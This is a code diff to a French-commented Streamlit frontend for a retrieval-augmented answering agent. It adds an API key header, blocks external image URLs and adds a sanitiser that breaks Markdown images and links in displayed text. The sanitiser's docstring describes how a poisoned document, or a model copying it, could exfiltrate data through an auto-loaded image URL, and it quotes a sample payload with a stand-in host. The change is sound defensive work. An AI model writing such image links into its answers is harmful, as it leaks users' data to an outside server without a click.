@@ -8,6 +8,9 @@ import httpx
 import streamlit as st
 
 API_URL = os.environ.get("API_URL", "http://localhost:8000")
+# La clé que l'API exige quand `API_KEY` est posée de son côté. Elle reste sur le
+# serveur Streamlit : le navigateur ne la voit jamais.
+EN_TETES = {"X-API-Key": os.environ["API_KEY"]} if os.environ.get("API_KEY") else {}
 
 # Doit suivre MAX_HISTORY_MESSAGES de src/api/schemas.py, que ce module ne peut
 # pas importer : l'image du frontend ne contient que src/frontend. L'API n'a
@@ -52,7 +55,7 @@ _init_session()
 # ─── Helpers API ──────────────────────────────────────────────────────────────
 
 def _api_post(path: str, payload: dict[str, Any]) -> dict[str, Any]:
-    resp = httpx.post(f"{API_URL}{path}", json=payload, timeout=120.0)
+    resp = httpx.post(f"{API_URL}{path}", json=payload, headers=EN_TETES, timeout=120.0)
     resp.raise_for_status()
     payload_recu: dict[str, Any] = resp.json()
     return payload_recu
@@ -82,7 +85,9 @@ def _stream_post(path: str, payload: dict[str, Any]) -> Iterator[dict[str, Any]]
     # La génération peut être longue, mais l'API envoie un signal toutes les 15 s :
     # deux minutes de silence veulent dire qu'elle ne répond plus.
     timeout = httpx.Timeout(10.0, read=120.0)
-    with httpx.stream("POST", f"{API_URL}{path}", json=payload, timeout=timeout) as resp:
+    with httpx.stream(
+        "POST", f"{API_URL}{path}", json=payload, headers=EN_TETES, timeout=timeout
+    ) as resp:
         if resp.is_error:
             resp.read()  # le motif est dans le corps, pas encore lu en flux
         resp.raise_for_status()
@@ -152,6 +157,27 @@ def situer_passage(chunk: dict[str, Any]) -> str:
         ou += f" — § {section[:60]}"
     langue = chunk.get("language") or ""
     return f"[{langue}] {ou}" if langue else ou
+
+
+# Les trois formes par lesquelles le Markdown va chercher ou cache une adresse : une
+# image, un lien dont le texte dit autre chose que sa cible, et la définition
+# « [x]: adresse » des liens par référence.
+_IMAGE = re.compile(r"!(?=\[)")
+_LIEN = re.compile(r"\](?=\((?=[^)]*[/\\&:]))")
+_DEFINITION = re.compile(r"\](?=:[\s>]*<?\S*[/\\&:])")
+
+
+def texte_sur(texte: str) -> str:
+    """Le même texte, sans image distante ni lien dont l'adresse est cachée.
+
+    Un document piégé, ou le modèle qui le recopie, peut écrire
+    « ![x](https://ailleurs/?q=…) » : le navigateur chargerait l'image SANS AUCUN
+    CLIC, et préviendrait ce serveur en lui passant ce que l'adresse contient. Une
+    espace suffit à défaire la syntaxe ; l'adresse reste lisible et copiable, et un
+    exemple de code reste juste. À appeler en DERNIER, sur ce qui part à l'écran.
+    """
+    texte = _IMAGE.sub("! ", texte)
+    return _DEFINITION.sub("] ", _LIEN.sub("] ", texte))
 
 
 def numeroter_citations(reponse: str, citations: list[dict[str, Any]]) -> str:
@@ -226,7 +252,7 @@ with st.sidebar:
     st.header("Historique")
     for msg in st.session_state.chat_history:
         role = "Vous" if msg["role"] == "user" else "Agent"
-        st.markdown(f"**{role} :** {msg['content'][:80]}…")
+        st.markdown(texte_sur(f"**{role} :** {msg['content'][:80]}…"))
 
     if st.session_state.chat_history and st.button("Effacer l'historique"):
         st.session_state.chat_history = []
@@ -279,7 +305,7 @@ if st.session_state.phase == "search":
 # ═══════════════════════════════════════════════════════════════════════════════
 
 elif st.session_state.phase == "select":
-    st.subheader(f"Sources trouvées pour : *{st.session_state.question}*")
+    st.subheader(texte_sur(f"Sources trouvées pour : *{st.session_state.question}*"))
 
     if not st.session_state.groups:
         st.warning("Aucune source trouvée. Essayez une autre question.")
@@ -304,7 +330,7 @@ elif st.session_state.phase == "select":
             # Identité réelle du document : deux ouvrages peuvent contenir un
             # chapitre du même nom.
             doc_id = group.get("source_path") or filename
-            title = f"{collection} › {filename}" if collection else filename
+            title = texte_sur(f"{collection} › {filename}" if collection else filename)
             # Pertinence dans [0, 1] : le score brut est un logit de
             # cross-encoder, non borné, illisible tel quel.
             relevance = group.get("best_relevance") or 0.0
@@ -331,7 +357,7 @@ elif st.session_state.phase == "select":
                     st.session_state[f"chunk_{eid}"] for eid in chunk_ids
                 )
                 st.checkbox(
-                    f"Tout sélectionner ({filename})",
+                    f"Tout sélectionner ({texte_sur(filename)})",
                     key=doc_key,
                     on_change=_toggle_doc,
                     args=(chunk_ids, doc_key),
@@ -341,10 +367,10 @@ elif st.session_state.phase == "select":
                 for chunk in chunks:
                     eid = chunk["element_id"]
                     chunk_relevance = chunk.get("relevance") or 0.0
-                    text_preview = chunk["document"][:200]
+                    text_preview = texte_sur(chunk["document"][:200])
 
                     checked = st.checkbox(
-                        f"{situer_passage(chunk)} · {chunk_relevance:.0%}",
+                        texte_sur(f"{situer_passage(chunk)} · {chunk_relevance:.0%}"),
                         key=f"chunk_{eid}",
                         help=text_preview,
                     )
@@ -377,7 +403,7 @@ elif st.session_state.phase == "select":
 # ═══════════════════════════════════════════════════════════════════════════════
 
 elif st.session_state.phase == "answer":
-    st.subheader(f"{st.session_state.question}")
+    st.subheader(texte_sur(st.session_state.question))
 
     answer_placeholder = st.empty()
 
@@ -400,7 +426,7 @@ elif st.session_state.phase == "answer":
                     answer_placeholder.markdown("_Recherche supplémentaire…_")
                 elif "token" in event:
                     acc += event["token"]
-                    answer_placeholder.markdown(acc + " ▌")
+                    answer_placeholder.markdown(texte_sur(acc) + " ▌")
                 elif "error" in event:
                     raise GenerationInterrompueError(event["error"])
                 elif event.get("done"):
@@ -432,7 +458,9 @@ elif st.session_state.phase == "answer":
             st.stop()
 
     answer: str = st.session_state.answer
-    answer_placeholder.markdown(numeroter_citations(answer, st.session_state.citations))
+    answer_placeholder.markdown(
+        texte_sur(numeroter_citations(answer, st.session_state.citations))
+    )
     for avis in avis_sur_la_reponse(
         answer,
         st.session_state.citations,
@@ -450,14 +478,15 @@ elif st.session_state.phase == "answer":
                 url = img["media_url"]
                 caption = f"[img:{img['element_id']}]"
                 try:
-                    if url.startswith("/"):
-                        # Chemin proxy /media : on télécharge via l'API
-                        # (le navigateur ne voit pas le réseau Docker interne)
-                        resp = httpx.get(f"{API_URL}{url}", timeout=30.0)
+                    # Chemin proxy /media : on télécharge via l'API (le navigateur ne
+                    # voit pas le réseau Docker interne). Toute autre adresse est
+                    # refusée : le navigateur irait la chercher lui-même.
+                    if url.startswith("/media/"):
+                        resp = httpx.get(f"{API_URL}{url}", headers=EN_TETES, timeout=30.0)
                         resp.raise_for_status()
                         st.image(resp.content, caption=caption)
                     else:
-                        st.image(url, caption=caption)
+                        st.caption(f"Image indisponible : {caption}")
                 except httpx.HTTPError:
                     st.caption(f"Image indisponible : {caption}")
 
@@ -474,12 +503,12 @@ elif st.session_state.phase == "answer":
                 if citation.get("section_title"):
                     where.append(f"§ {citation['section_title']}")
                 suffix = ", ".join(where)
-                st.markdown(
+                st.markdown(texte_sur(
                     f"**[{numero}]** **{name or 'document inconnu'}**"
                     + (f" — {suffix}" if suffix else "")
                     + f"  `[src:{citation['element_id']}]`  \n"
                     f"  _{citation['text_excerpt']}_"
-                )
+                ))
 
     if st.session_state.search_count > 1:
         st.caption(f"{st.session_state.search_count} recherche(s) effectuée(s)")
